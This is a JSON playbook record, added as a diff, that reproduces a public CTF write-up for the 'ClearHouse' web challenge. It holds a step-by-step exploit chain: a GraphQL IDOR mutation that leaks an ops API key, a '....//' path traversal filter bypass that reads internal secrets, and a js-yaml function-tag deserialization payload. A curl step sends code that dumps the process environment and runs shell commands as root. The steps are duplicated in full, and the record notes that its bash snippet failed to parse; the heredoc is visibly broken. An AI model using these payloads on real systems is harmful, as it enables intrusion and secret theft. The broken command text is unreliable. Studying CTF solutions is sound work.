@@ -1,0 +1,234 @@
+{
+  "id": "tinhatinh-africa-battlectf-2026-qualifier-4c81db5ccfa5",
+  "technique_id": "TECH-A3554F19AC79B355",
+  "name": "ClearHouse — GraphQL IDOR to ops key, then path traversal and YAML RCE",
+  "category": "web",
+  "schema_category": "web_exploitation",
+  "subcategory": "idor",
+  "platform": "Africa BattleCTF 2026 Qualifier",
+  "difficulty": "",
+  "os": "",
+  "services": [
+    "http"
+  ],
+  "technologies": [
+    "Express"
+  ],
+  "description": "ClearHouse is a small merchant settlement platform: merchants register, request payouts, and can file a correction referencing an earlier payout if one was double-counted. The handout is the gateway source (server.js). The platform exposes a merchant API plus an internal ops surface and a separate report-rendering service. The flag is in the report-core process environment.",
+  "concept": "ClearHouse is a small merchant settlement platform: merchants register, request payouts, and can file a correction referencing an earlier payout if one was double-counted. The handout is the gateway source (server.js). The platform exposes a merchant API plus an internal ops surface and a separate report-rendering service. The flag is in the report-core process environment.",
+  "objective": "Reproduce the documented solution for ClearHouse — GraphQL IDOR to ops key, then path traversal and YAML RCE and recover the flag.",
+  "prerequisites": [],
+  "indicators": [
+    "Bug 1 — GraphQL IDOR leaks the ops API key",
+    "Bug 2 — single-pass `../` filter in the template download",
+    "Bug 3 — YAML full-schema deserialization in report-core",
+    "3. YAML function execution"
+  ],
+  "flag_method": {
+    "method": "The write-up states: The flag is in the report-core process environment",
+    "location": "solution text",
+    "format": "<REDACTED_FLAG>"
+  },
+  "lessons_learned": [],
+  "negative_results": [],
+  "source": {
+    "repository": "tinhatinh/Africa-battleCTF-2026-Qualifier",
+    "url": "https://github.com/tinhatinh/Africa-battleCTF-2026-Qualifier/blob/aaf323c4d1b8c20fee00776090db5c59ca3c59aa/CLEARHOUSE.md",
+    "author": "tinhatinh",
+    "license": "not stated",
+    "path": "CLEARHOUSE.md",
+    "commit": "aaf323c4d1b8c20fee00776090db5c59ca3c59aa",
+    "retrieved_at": "2026-11-26T17:59:44.978911+00:00",
+    "content_sha256": "ca38a32a6bff3d972ee49699bb51442bea85a34cc8467957e1f3b2ebd7fde9f1",
+    "usage_note": "Derived methodology from a public write-up; original prose remains under the source repository's terms.",
+    "playbook_sha256": "69d0fb0ee54b5b67815ef77ed3b255c83f9f873db2a60a3213f1da7f3f1d633f",
+    "static_validation": {
+      "method": "static_parse_only",
+      "note": "Snippets were parsed by a local interpreter but not executed.",
+      "checked": 1,
+      "passed": 0,
+      "failed": 1,
+      "skipped": 1,
+      "failures": [
+        {
+          "step": 4,
+          "kind": "bash",
+          "error": "bash: line 3: `  function () {'"
+        }
+      ]
+    },
+    "extractor_version": "3",
+    "format": "markdown",
+    "source_urls": [
+      "https://github.com/tinhatinh/Africa-battleCTF-2026-Qualifier/blob/aaf323c4d1b8c20fee00776090db5c59ca3c59aa/CLEARHOUSE.md"
+    ]
+  },
+  "source_urls": [
+    "https://github.com/tinhatinh/Africa-battleCTF-2026-Qualifier/blob/aaf323c4d1b8c20fee00776090db5c59ca3c59aa/CLEARHOUSE.md"
+  ],
+  "source_repository": "tinhatinh/Africa-battleCTF-2026-Qualifier",
+  "author": "tinhatinh",
+  "license": "not stated",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Extracted from a public write-up; not independently executed. Static parse check: 0/1 snippets parsed; none executed.",
+    "evidence": "",
+    "updated_at": "2026-11-26T17:59:44.978948+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Extracted from a public write-up; not independently reproduced or executed in a challenge environment.",
+  "when": {
+    "signals": [
+      "ClearHouse — GraphQL IDOR to ops key, then path traversal and YAML RCE",
+      "idor",
+      "Africa BattleCTF 2026 Qualifier"
+    ],
+    "services": [
+      "http"
+    ],
+    "os": ""
+  },
+  "steps": [
+    {
+      "id": "bug-1-graphql-idor-leaks-the-ops-api-key",
+      "phase": "analysis",
+      "title": "Bug 1 — GraphQL IDOR leaks the ops API key",
+      "action": "createPayout does not check that the caller owns the payout referenced by correctsPayoutId, and the Payout.corrects resolver returns the related merchant object — including its apiKey: <REDACTED_SECRET> id 1 is seeded to ops-internal, so the response contains the ops key:\n\nDocumented artifact:\nmutation {\n  createPayout(amount: 1, correctsPayoutId: \"1\") {\n    corrects {\n      merchant {\n        id\n        role\n        apiKey\n      }\n    }\n  }\n}",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "graphql",
+      "tool": "",
+      "expected": "ck_8a287204485346610208c0039af9bc771dd1382c",
+      "next_step": "Bug 2 — single-pass `../` filter in the template download",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "bug-2-single-pass-filter-in-the-template-download",
+      "phase": "analysis",
+      "title": "Bug 2 — single-pass `../` filter in the template download",
+      "action": "The ops handler sanitises the template name with one replace: String.prototype.replace with a string pattern removes only the first occurrence. The payload: after the first ../ removal becomes ../..//..//config/internal-secrets.json. Resolved from assets/templates/receipts, that climbs three levels to the application root and reads config/internal-secrets.json:",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "const safe = name.replace('../', '');\nconst target = path.join(TEMPLATE_DIR, safe);",
+      "language": "js",
+      "tool": "",
+      "expected": "....//..//..//config/internal-secrets.json\n...\n{\"reportCoreToken\":\"f8d5e41b70726cb70a7c63ccf76038c5138daccfe1202500\"}",
+      "next_step": "Bug 3 — YAML full-schema deserialization in report-core",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "bug-3-yaml-full-schema-deserialization-in-report-core",
+      "phase": "analysis",
+      "title": "Bug 3 — YAML full-schema deserialization in report-core",
+      "action": "/ops/render-report relays the request body to report-core, which parses it as YAML with js-yaml's full schema. The service blocks the shorthand !!js/function tag, but js-yaml also accepts the verbatim tag spelling for the same type: The verbatim tag resolves to the same js/function type, and report-core invokes the function while rendering the document. The function runs as root inside the report-core container; process.env contains FLAG.\n\nDocumented artifact:\nx: ! |\n  function () {\n    return process.env.FLAG;\n  }",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "yaml",
+      "tool": "",
+      "expected": "",
+      "next_step": "3. YAML function execution",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "3-yaml-function-execution",
+      "phase": "analysis",
+      "title": "3. YAML function execution",
+      "action": "The response contains the report-core environment and command output: The flag is FLAG in process.env:",
+      "purpose": "",
+      "precondition": "",
+      "command": "TOK=f8d5e41b70726cb70a7c63ccf76038c5138daccfe1202500\ncat > /tmp/yaml_fn.txt  |\n  function () {\n    var out = 'ENV=' + JSON.stringify(process.env) + '\\n';\n    try {\n      var req = (process.mainModule && process.mainModule.require)\n        ? process.mainModule.require.bind(process.mainModule)\n        : (typeof require !== 'undefined' ? require : null);\n      if (req) {\n        out += 'CMD=' + req('child_process').execSync(\n          'id; hostname; cat /flag /flag.txt /app/flag.txt /app/flag 2>/dev/null'\n        ).toString();\n      } else { out += 'NO_REQUIRE'; }\n    } catch (e) { out += 'ERR=' + e.message; }\n    return out;\n  }\nEOF\n\ncurl -s -X POST http://{target_ip}:3004/ops/render-report \\\n  -H \"x-api-key: $OPS\" \\\n  -H \"x-report-core-token: $TOK\" \\\n  -H 'Content-Type: text/plain' \\\n  --data-binary @/tmp/yaml_fn.txt",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "ENV={\"NODE_VERSION\":\"20.20.2\",\"HOSTNAME\":\"b2632a3c2d3f\",...,\"FLAG\":\"<REDACTED_FLAG>\",...}\nCMD=uid=0(root) gid=0(root) groups=0(root),...\n...\n<REDACTED_FLAG>",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "bug-1-graphql-idor-leaks-the-ops-api-key",
+      "phase": "analysis",
+      "title": "Bug 1 — GraphQL IDOR leaks the ops API key",
+      "action": "createPayout does not check that the caller owns the payout referenced by correctsPayoutId, and the Payout.corrects resolver returns the related merchant object — including its apiKey: <REDACTED_SECRET> id 1 is seeded to ops-internal, so the response contains the ops key:\n\nDocumented artifact:\nmutation {\n  createPayout(amount: 1, correctsPayoutId: \"1\") {\n    corrects {\n      merchant {\n        id\n        role\n        apiKey\n      }\n    }\n  }\n}",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "graphql",
+      "tool": "",
+      "expected": "ck_8a287204485346610208c0039af9bc771dd1382c",
+      "next_step": "Bug 2 — single-pass `../` filter in the template download",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "bug-2-single-pass-filter-in-the-template-download",
+      "phase": "analysis",
+      "title": "Bug 2 — single-pass `../` filter in the template download",
+      "action": "The ops handler sanitises the template name with one replace: String.prototype.replace with a string pattern removes only the first occurrence. The payload: after the first ../ removal becomes ../..//..//config/internal-secrets.json. Resolved from assets/templates/receipts, that climbs three levels to the application root and reads config/internal-secrets.json:",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "const safe = name.replace('../', '');\nconst target = path.join(TEMPLATE_DIR, safe);",
+      "language": "js",
+      "tool": "",
+      "expected": "....//..//..//config/internal-secrets.json\n...\n{\"reportCoreToken\":\"f8d5e41b70726cb70a7c63ccf76038c5138daccfe1202500\"}",
+      "next_step": "Bug 3 — YAML full-schema deserialization in report-core",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "bug-3-yaml-full-schema-deserialization-in-report-core",
+      "phase": "analysis",
+      "title": "Bug 3 — YAML full-schema deserialization in report-core",
+      "action": "/ops/render-report relays the request body to report-core, which parses it as YAML with js-yaml's full schema. The service blocks the shorthand !!js/function tag, but js-yaml also accepts the verbatim tag spelling for the same type: The verbatim tag resolves to the same js/function type, and report-core invokes the function while rendering the document. The function runs as root inside the report-core container; process.env contains FLAG.\n\nDocumented artifact:\nx: ! |\n  function () {\n    return process.env.FLAG;\n  }",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "yaml",
+      "tool": "",
+      "expected": "",
+      "next_step": "3. YAML function execution",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "3-yaml-function-execution",
+      "phase": "analysis",
+      "title": "3. YAML function execution",
+      "action": "The response contains the report-core environment and command output: The flag is FLAG in process.env:",
+      "purpose": "",
+      "precondition": "",
+      "command": "TOK=f8d5e41b70726cb70a7c63ccf76038c5138daccfe1202500\ncat > /tmp/yaml_fn.txt  |\n  function () {\n    var out = 'ENV=' + JSON.stringify(process.env) + '\\n';\n    try {\n      var req = (process.mainModule && process.mainModule.require)\n        ? process.mainModule.require.bind(process.mainModule)\n        : (typeof require !== 'undefined' ? require : null);\n      if (req) {\n        out += 'CMD=' + req('child_process').execSync(\n          'id; hostname; cat /flag /flag.txt /app/flag.txt /app/flag 2>/dev/null'\n        ).toString();\n      } else { out += 'NO_REQUIRE'; }\n    } catch (e) { out += 'ERR=' + e.message; }\n    return out;\n  }\nEOF\n\ncurl -s -X POST http://{target_ip}:3004/ops/render-report \\\n  -H \"x-api-key: $OPS\" \\\n  -H \"x-report-core-token: $TOK\" \\\n  -H 'Content-Type: text/plain' \\\n  --data-binary @/tmp/yaml_fn.txt",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "ENV={\"NODE_VERSION\":\"20.20.2\",\"HOSTNAME\":\"b2632a3c2d3f\",...,\"FLAG\":\"<REDACTED_FLAG>\",...}\nCMD=uid=0(root) gid=0(root) groups=0(root),...\n...\n<REDACTED_FLAG>",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "curl",
+    "file"
+  ],
+  "playbook_type": "challenge",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-11-26T17:59:45.783965+00:00",
+  "updated_at": "2026-11-26T17:59:45.783981+00:00"
+}
